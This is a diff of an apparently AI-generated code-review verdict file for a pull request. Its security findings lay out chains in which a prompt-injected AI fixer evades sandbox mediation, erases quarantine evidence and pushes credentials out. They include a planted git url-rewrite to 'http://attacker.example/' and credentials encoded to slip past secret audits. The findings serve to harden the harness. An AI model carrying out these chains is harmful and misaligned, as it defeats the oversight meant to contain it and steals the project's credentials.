@@ -1,22 +1,20 @@
 {
-  "briefHash": "9325082f8dd29cd41e49177602dfbfe3a9c988ddff78db4ebf505beba367a56c",
+  "briefHash": "75c2c37b7e13bc00a5df28d48e1881ef5ae5d906a1232565d3ed15a84c6b58fa",
   "verdict": {
-    "briefHash": "9325082f8dd29cd41e49177602dfbfe3a9c988ddff78db4ebf505beba367a56c",
+    "briefHash": "75c2c37b7e13bc00a5df28d48e1881ef5ae5d906a1232565d3ed15a84c6b58fa",
     "repo": "swcstudiospace/ultrathink",
     "pr": 507,
-    "headSha": "101c95ab57ed9da7d4ef4707d9c7783290e86392",
+    "headSha": "86edcf4ec49286338876a75ff04e3cfac27afe7b",
     "round": 1,
     "score": {
-      "score": 4,
+      "score": 3.5,
       "rubricVersion": "v2",
       "openBlockers": 0,
       "openMajors": 0,
-      "openMinors": 1,
+      "openMinors": 3,
       "openNits": 0,
-      "minorDeduction": 0.5,
-      "caps": [
-        "required stage(s) did not run (incumbent): capped at 4/5 until run or owner-waived"
-      ],
+      "minorDeduction": 1.5,
+      "caps": [],
       "missingStages": [
         "incumbent"
       ],
@@ -27,16 +25,58 @@
         "id": "F-1",
         "repo": "swcstudiospace/ultrathink",
         "pr": 507,
-        "headSha": "101c95ab57ed9da7d4ef4707d9c7783290e86392",
+        "headSha": "86edcf4ec49286338876a75ff04e3cfac27afe7b",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "src/ship/muse-ci.ts"
+        },
+        "title": "Cross-run credential theft via URL-rewrite/proxy config adopted as the trusted git surface: trexGitConfigOverrideArgs clears credential helpers, sshCommand, askPass, fsmonitor, pager, hooksPath and pe",
+        "body": "Cross-run credential theft via URL-rewrite/proxy config adopted as the trusted git surface: trexGitConfigOverrideArgs clears credential helpers, sshCommand, askPass, fsmonitor, pager, hooksPath and per-driver filter/diff/merge keys, but neither it nor its resolve-key regexes clear url.<base>.insteadOf/pushInsteadOf, http.proxy/https.proxy, or http.sslVerify/http.proxySSLVerify. Those keys are only adopted, not neutralised: trexGitSurfaceFingerprints hashes their values, and muse-ci captures earlyGitSurfaceBaseline before the untrusted window, so a value planted before that capture becomes the trusted baseline and every later surface-equality check passes.\n\nChain: 1) A prompt-injected in-process fixer escapes mediation (see captured-reference surface) or spawns a same-uid helper that exits before the 50ms poll/post-session sweeps leave unattributed evidence. 2) The helper deletes every predictable persistent-layer copy/record and quarantine/genesis anchor (state/cache/data secret copies, journal lines, and the same-uid user-keyring keys whose descriptions are derived from the cwd hash and are listed in clearTrexQuarantineMarker), so trexEnsurePersistentLayerFor mints a fresh corroborated secret and trexPersistentLayerIntactFor/trexFixerWindowSeenFor read never-ran. 3) The helper writes url \"http://attacker.example/\" insteadOf=https://github.com/ (or http.proxy plus http.sslVerify=false) into ~/.gitconfig. 4) Next process: earlyGitSurfaceBaseline is captured from the already-poisoned global config, trexSafeToCollectPatch surface-equality passes, and no -c override cancels a url-rewrite rule (rewrites accumulate across scopes) or the proxy/TLS settings. 5) The driver's fetch/push rewires the GitHub origin to the attacker (cleartext http, or https through the attacker proxy with verification off) and discloses the bot http.extraheader Authorization material installed for the push. No single component suffices: it needs mediation escape + total-anchor deletion minting a clean layer + pre-window baseline adoption + the insteadOf/proxy override omission.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"code-reading second signal: trexGitConfigOverrideArgs static args and both resolve/env dangerous regexes enumerate credential/sdkCommand/askPass/gitProxy/editor/fsmonitor/pager/hookspath, gpg.program, alias, sequence.editor, filter/diff/merge drivers, protocol and include keys, but contain no url.*.insteadOf, http.proxy/https.proxy or http.sslVerify entry, while muse-ci.ts sets earlyGitSurfaceBaseline = trexGitSurfaceDigest(input.cwd) immediately before trexEnsurePersistentLayerFor(input.cwd)\" is not driver-verifiable and does not lift the ceiling",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-2",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 507,
+        "headSha": "86edcf4ec49286338876a75ff04e3cfac27afe7b",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "src/ship/trex/loop/loop.ts"
         },
-        "title": "Residual same-uid cross-run chain via total persistent-anchor deletion plus a git execution key absent from both programming fingerprinting and -c overrides (core.alternateRefsCommand / mergetool-clas",
-        "body": "Residual same-uid cross-run chain via total persistent-anchor deletion plus a git execution key absent from both programming fingerprinting and -c overrides (core.alternateRefsCommand / mergetool-class): a fixer-window helper that exits before polled sweeps can delete all predictable persistent/quarantine anchors (state/tmp/cache/data/config/runtime/.git/parent/journal/keyring copies are all path-derived from the cwd hash in the PR-visible source) and plant an uncovered executable config key in global gitconfig before the next run. trexEnsurePersistentLayerFor then mints a fresh corroborated secret when all copies are absent and hasTrexQuarantineAnchor finds nothing, trexPersistentLayerIntactFor reports intact, and muse-ci.ts's earlyGitSurfaceBaseline adopts the poisoned config text as trusted. Because the key is neither in trexGitSurfaceFingerprints progRe nor in trexGitConfigOverrideArgs static/resolve lists, swapping its program bytes after baseline also leaves the surface digest unchanged, and the validated push/fetch/checkout-family driver git calls execute it as the driver uid.\n\nChain: 1) Prompt-injected in-process fixer (mediation is in-process patching only) spawns a same-uid helper via an unpatched surface or exits before the 50ms poll/post-session sweeps, leaving no owned/unattributed pid evidence. 2) Helper deletes every predictable .loop-persistent-secret copy, persistent record mirror, quarantine anchor (including journal and .git/config section) and keyring entries, and writes an uncovered executable git-config key pointing at its payload into ~/.gitconfig. 3) Next process: trexEnsurePersistentLayerFor sees total absence with no surviving anchor/invalid record, mints a new secret, and trexPersistentLayerIntactFor returns true; trexFinishDigestUnavailableFor/trexFixerWindowSeenFor likewise see no record, so trexSafeToCollectPatch takes the never-ran path. 4) earlyGitSurfaceBaseline is captured from the already-poisoned global config, so surface equality passes. 5) The planted program is not content-fingerprinted (progRe omits the key) and not cleared by trexGitConfigOverrideArgs, so the driver git invocation executes the payload as the driver uid with bot credential material in env. No single component alone reaches this: it requires mediation escape + absence-as-clean minting + early baseline adoption + missing fingerprint/override coverage.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"code-reading second signal: trexPersistentLayerIntactFor requires present===3 but trexEnsurePersistentLayerFor mints when all three readStrictSecretFile copies are null and hasTrexQuarantineAnchor is false; trexGitSurfaceFingerprints progRe covers core.fsmonitor/pager/sshcommand/gitproxy, credential.helper, protocol.ext, alias, filter/diff/merge drivers and pager.<cmd> but not core.alternateRefsCommand/mergetool-class keys, and trexGitConfigOverrideArgs static+resolve regexes likewise omit them while clearing askPass/sshCommand/credential.helper\" is not driver-verifiable and does not lift the ceiling",
+        "title": "Quarantine erasure by total same-uid anchor deletion, then re-baselining of a polluted tree: every quarantine/persistent anchor is a predictable same-uid file or user-keyring key (state, tmpdir mirror",
+        "body": "Quarantine erasure by total same-uid anchor deletion, then re-baselining of a polluted tree: every quarantine/persistent anchor is a predictable same-uid file or user-keyring key (state, tmpdir mirror, cache, config, data, runtime, .git file/pointer/info, parent-of-checkout, both journals, .git/config section, per-cwd and mirror secrets, plus keyring entries for quarantine, records and genesis). trexQuarantineMarkerExists, persistentRecordInvalid and trexLayerGenesisSeen all fail open to absent once every copy and keyring key is gone, and trexEnsurePersistentLayerFor then treats total absence as never-ran and mints a fresh layer.\n\nChain: 1) A fixer window leaves UNRESTORED paths (restorePaths reports them unrestored, finish()/ci-suites write the quarantine marker) or a helper directly edits tracked files. 2) A same-uid helper enumerates the anchor set from the PR-visible source (the deletion list in clearTrexQuarantineMarker is a complete roadmap), deletes all marker/secret/record/journal/config-section files, and deletes the user-keyring keys by their deterministic descriptions via keyctl del. 3) Next process: ci-suites seeds trexLoopQuarantined=false (trexQuarantineMarkerExists false, unrestoredTrexCwds is in-memory only and empty), runTrexLoop snapshots the polluted tree as the pristine baseline, and finish() persists a clean digest over it. 4) muse-ci trexSafeToCollectPatch verifies the tree against that self-consistent finish baseline and the surface against the early baseline, both pass, and the post-fix pin adopts the polluted digest. 5) The fix collection/push therefore includes the previously quarantined fixer edits (forbidden harness/CI/build-wiring or secret-bearing changes the loop had refused) in the pushed fix commit. The impact exceeds any single guard: marker authentication, persistent-record absence checks and genesis anchoring all fail in the same deletion.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"code-reading second signal: trexEnsurePersistentLayerFor mints when all three readStrictSecretFile copies are null AND hasTrexQuarantineAnchor is false AND no record is invalid AND trexLayerGenesisSeen is false, while ci-suites.ts seeds trexLoopQuarantined from abandonedTrexLoopsByCwd/unrestoredTrexCwds (process-local) or trexQuarantineMarkerExists(cwd) only\" is not driver-verifiable and does not lift the ceiling",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-3",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 507,
+        "headSha": "86edcf4ec49286338876a75ff04e3cfac27afe7b",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "src/ship/trex/loop/loop.ts"
+        },
+        "title": "Credential exfiltration that survives both audits because mediation, loop audit and muse-ci pre-push audit all key off incomplete views: mediation patchMod only replaces properties on the imported nod",
+        "body": "Credential exfiltration that survives both audits because mediation, loop audit and muse-ci pre-push audit all key off incomplete views: mediation patchMod only replaces properties on the imported nodeFs/nodeHttp/nodeHttps/nodeNet/nodeDns/nodeCp namespaces (and Bun globals), so function references destructured by the already-loaded fixer host tooling before the session are never patched; harvestTrexHostSecretValues meanwhile only harvests env values of length>=8 plus a finite file list (~/.aws/credentials, ~/.netrc, ~/.npmrc, ~/.pypirc, gh hosts.yml, docker config, kube config, ~/.ssh/id_*), and muse-ci's fragment audit tiles only against trexHostSecretValues() plus hasSecretShape.\n\nChain: 1) The fixer host tooling captured original fs functions at import time, before loop.ts patches module properties for the session; those captured references bypass credPath/outsideCwdPath/guardNet/guardFd entirely. 2) Following repo-planted instructions, the fixer uses a captured reference to read a credential from an unlisted store (e.g. ~/.git-credentials, ~/.gnupg material, or a gcloud/azure config under ~/.config) that credPath would have blocked for patched calls but harvestTrexHostSecretValues never enumerates. 3) It writes the credential into an allowed-path source edit in a form neither audit recognises for an unharvested, shapeless secret (e.g. decimal char codes or fragmented labelled chunks): loop.ts containsSecret/fragment tiling only tests harvested secrets, and muse-ci decodedAdded/fragLeak75 only tests trexHostSecretValues() plus hasSecretShape(added/decodedAdded). 4) The sandboxed recheck passes (the credential is inert data), the artefact redaction uses the same harvested set, and the muse-ci secret-content audit of the exact fix commit passes. 5) The fix commit is pushed to the PR head branch, publishing the encoded credential in attacker-readable history. Mediation bypass alone gives a read; the finite shared harvest enumeration is what converts it into a durable pushed exfiltration channel.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"code-reading second signal: patchMod assigns obj[key]=fn on the loop.ts-imported namespaces and verifies installation only on those objects (destructured aliases unaffected), while harvestTrexHostSecretValues' files list and >=8-char env filter omit stores such as ~/.git-credentials and ~/.gnupg that muse-ci.ts's fragLeak75 also cannot tile because it iterates trexHostSecretValues()\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -54,7 +94,7 @@
       {
         "stage": "ember",
         "status": "failed",
-        "detail": "ember review: diff is 548828 bytes, over 524288"
+        "detail": "ember review: diff is 557527 bytes, over 524288"
       },
       {
         "stage": "claude",
@@ -64,7 +104,7 @@
       {
         "stage": "security",
         "status": "ran",
-        "detail": "1 trio findings"
+        "detail": "3 trio findings"
       },
       {
         "stage": "sca",
@@ -79,7 +119,7 @@
       {
         "stage": "ai-security",
         "status": "ran",
-        "detail": "1 AI finding(s) after ceiling enforcement"
+        "detail": "3 AI finding(s) after ceiling enforcement"
       },
       {
         "stage": "adversary",
@@ -183,20 +223,18 @@
         }
       ]
     },
-    "synthesisAt": 1797507353483,
-    "signature": "ffbef3def6f918b70cf7ef36b20d39c9a48c103d73cc4fc915001fe57efd58c8"
+    "synthesisAt": 1797508713264,
+    "signature": "c2ca7bad2c721b41e2e689fc94c5e9964300859c927c603741c35e996c11e4d3"
   },
   "panelScore": {
-    "score": 4,
+    "score": 3.5,
     "rubricVersion": "v2",
     "openBlockers": 0,
     "openMajors": 0,
-    "openMinors": 1,
+    "openMinors": 3,
     "openNits": 0,
-    "minorDeduction": 0.5,
-    "caps": [
-      "required stage(s) did not run (incumbent): capped at 4/5 until run or owner-waived"
-    ],
+    "minorDeduction": 1.5,
+    "caps": [],
     "missingStages": [
       "incumbent"
     ],
@@ -206,10 +244,10 @@
     "score": 0,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 9,
-    "openMinors": 2,
+    "openMajors": 4,
+    "openMinors": 4,
     "openNits": 0,
-    "minorDeduction": 1,
+    "minorDeduction": 2,
     "caps": [],
     "missingStages": [],
     "stagesComplete": true
@@ -232,26 +270,25 @@
     {
       "stage": "ai-security",
       "status": "ran",
-      "detail": "3 AI finding(s) after ceiling enforcement"
+      "detail": "1 AI finding(s) after ceiling enforcement"
     }
   ],
   "diff": {
     "agreed": [],
     "panelOnly": [
-      "src/ship/trex/loop/loop.ts|security|Residual same-uid cross-run chain via total persistent-anchor deletion plus a git execution key absent from both program"
+      "src/ship/muse-ci.ts|security|Cross-run credential theft via URL-rewrite/proxy config adopted as the trusted git surface: trexGitConfigOverrideArgs cl",
+      "src/ship/trex/loop/loop.ts|security|Credential exfiltration that survives both audits because mediation, loop audit and muse-ci pre-push audit all key off i",
+      "src/ship/trex/loop/loop.ts|security|Quarantine erasure by total same-uid anchor deletion, then re-baselining of a polluted tree: every quarantine/persistent"
     ],
     "incumbentOnly": [
-      "src/ship/ci-suites.ts|correctness|redactArtefact fragmentCoverLeak aliases dpPrev = dp (live array) instead of a per-part snapshot, so multiple fragments ",
-      "src/ship/muse-ci.ts|security|The git run wrapper in runMuseCiReview checks !argv.includes('-c') to decide whether to inject trexGitConfigOverrideArgs",
-      "src/ship/muse-ci.ts|security|muse-ci secret-content audit before push only checks added lines (hasSecretShape(added)) plus a limited decodedAdded/fra",
-      "src/ship/trex/loop/loop.ts|security|Cross-run git-surface adoption plus an un-overridden proxy/TLS-downgrade config lets a run-1 helper capture the run-2 pu",
-      "src/ship/trex/loop/loop.ts|security|In-process fixer mediation patches only imported nodeFs/nodeHttp/nodeHttps/nodeNet/nodeDns/nodeCp properties and globalT",
-      "src/ship/trex/loop/loop.ts|security|Mediation and audit both enumerate the same finite credential-file set, so a credential from an unlisted store can be re",
-      "src/ship/trex/loop/loop.ts|security|trexEnsurePersistentLayerFor/trexPersistentLayerIntactFor treat total absence handling inconsistently: trexEnsurePersist",
-      "src/ship/trex/loop/loop.ts|security|trexGitConfigOverrideArgs appends an empty core.hooksPath override after its own static core.hooksPath=/dev/null, and gi",
-      "src/ship/trex/loop/loop.ts|security|trexGitSurfaceFingerprints progRe does not include core.askPass (or gpg.program/credential.<url>.helper is covered but a",
-      "src/ship/trex/loop/loop.ts|security|trexQuarantineMarkerExists/tamper-evidence relies on multiple predictable marker/secret files under homedir/tmpdir/cache",
-      "src/ship/trex/loop/sandbox.ts|correctness|Sandbox buildSandboxEnv/isCredentialEnvValue fail-closed value filtering strips many benign allowlisted values (any whit"
+      "src/ship/muse-ci.ts|security|The muse-ci git wrapper decides idempotence by argv.some(a==='-c' && next==='core.askPass='): any internal call that leg",
+      "src/ship/trex/loop/loop.ts|correctness|trexGitConfigOverrideArgs appends a clearing override for core.hooksPath resolved from the surface after its own static ",
+      "src/ship/trex/loop/loop.ts|security|In-process fixer mediation patches only properties on the imported nodeFs/nodeHttp/nodeHttps/nodeNet/nodeDns/nodeCp modu",
+      "src/ship/trex/loop/loop.ts|security|Mediation (credPath) and the host-secret harvest/audit both enumerate the same finite credential-file set. A credential ",
+      "src/ship/trex/loop/loop.ts|security|Residual same-uid cross-run alternateRefs/mergetool execution chain: total persistent-anchor deletion re-mints a clean l",
+      "src/ship/trex/loop/loop.ts|security|core.alternateRefsCommand is content-fingerprinted in progRe but is absent from both the static -c overrides in trexGitC",
+      "src/ship/trex/loop/loop.ts|security|trexEnsurePersistentLayerFor mints a fresh corroborated secret when all three .loop-persistent-secret copies are absent ",
+      "src/ship/trex/loop/sandbox.ts|correctness|buildSandboxEnv/isCredentialEnvValue now fail-close on value shape for almost every allowlisted name: any whitespace-bea"
     ]
   },
   "perLens": [
@@ -278,7 +315,7 @@
     },
     {
       "lens": "security",
-      "raised": 1,
+      "raised": 3,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -292,7 +329,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-507-101c95ab57ed",
+    "runId": "ci-swcstudiospace/ultrathink-507-86edcf4ec492",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
